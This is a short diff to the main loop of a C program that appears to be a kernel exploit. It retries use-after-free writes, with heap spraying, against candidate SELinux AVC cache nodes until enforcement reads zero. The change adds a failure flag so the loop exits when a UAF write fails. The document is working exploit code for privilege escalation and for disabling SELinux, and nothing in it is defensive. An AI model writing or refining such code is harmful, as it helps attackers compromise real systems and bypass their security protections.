@@ -2733,6 +2733,7 @@ int main(int argc, char **argv) {
                  * the next one, so repeated rounds do not retry the same
                  * node.  ncand == 1 keeps the old behavior. */
                 int ci = rep_n - 1 - (round % rep_n);
+                int wfail = 0;
 
                 /* The AVC decision stays cached after the first denial, so a
                  * later round may find no new node.  Retry the known node a
@@ -2741,6 +2742,7 @@ int main(int argc, char **argv) {
                     if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                          spread_ms) < 0) {
                         fprintf(stderr, "[-] avc: UAF write failed\n");
+                        wfail = 1;
                         break;
                     }
                     spray_drain();
@@ -2756,6 +2758,8 @@ int main(int argc, char **argv) {
                            ci, t + 1, enf);
                     if (enf == 0) avc_ok = 1;
                 }
+                if (wfail)
+                    break;
             } else if (cur_mode == 1) {
                 int wfail = 0;
                 for (int ci = 0; ci < rep_n; ci++) {
